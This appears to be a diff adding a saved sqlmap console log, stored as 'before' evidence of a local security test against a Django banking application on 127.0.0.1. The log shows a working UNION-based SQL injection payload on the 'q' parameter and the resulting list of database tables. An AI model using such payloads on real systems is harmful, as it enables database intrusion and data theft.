@@ -1,0 +1,52 @@
+        ___
+       __H__
+ ___ ___[)]_____ ___ ___  {1.10.12#pip}
+|_ -| . [)]     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 22:22:55 /2026-12-10/
+
+[?1049h[22;0;0t[1;24r(B[m[4l[?7h[24;1H[?1049l[23;0;0t[?1l>[22:22:55] [WARNING] using '/downloads/evidence/sqlmap-before' as the output directory
+[22:22:55] [INFO] testing connection to the target URL
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 6 columns (custom)
+    Payload: q=rent' UNION ALL SELECT NULL,CHAR(113,98,112,107,113)||CHAR(110,120,82,81,82,82,71,111,121,86,114,110,122,85,68,108,98,66,97,75,72,120,122,88,112,110,76,110,68,103,77,116,120,112,75,109,98,116,112,99)||CHAR(113,112,118,118,113),NULL,NULL,NULL,NULL-- eIfZ
+---
+[22:22:55] [INFO] testing SQLite
+[22:22:55] [INFO] confirming SQLite
+[22:22:55] [INFO] actively fingerprinting SQLite
+[22:22:55] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
+[22:22:55] [WARNING] on SQLite it is not possible to enumerate databases (use only '--tables')
+[22:22:55] [INFO] fetching tables for database: 'SQLite_masterdb'
+[22:22:56] [WARNING] reflective value(s) found and filtering out
+<current>
+[15 tables]
++--------------------------------+
+| accounts_user                  |
+| accounts_user_groups           |
+| accounts_user_user_permissions |
+| auth_group                     |
+| auth_group_permissions         |
+| auth_permission                |
+| banking_auditlog               |
+| banking_bankaccount            |
+| banking_loginattempt           |
+| banking_transaction            |
+| django_admin_log               |
+| django_content_type            |
+| django_migrations              |
+| django_session                 |
+| sqlite_sequence                |
++--------------------------------+
+
+[22:22:56] [INFO] fetched data logged to text files under '/downloads/evidence/sqlmap-before/127.0.0.1'
+
+[*] ending @ 22:22:56 /2026-12-10/
+
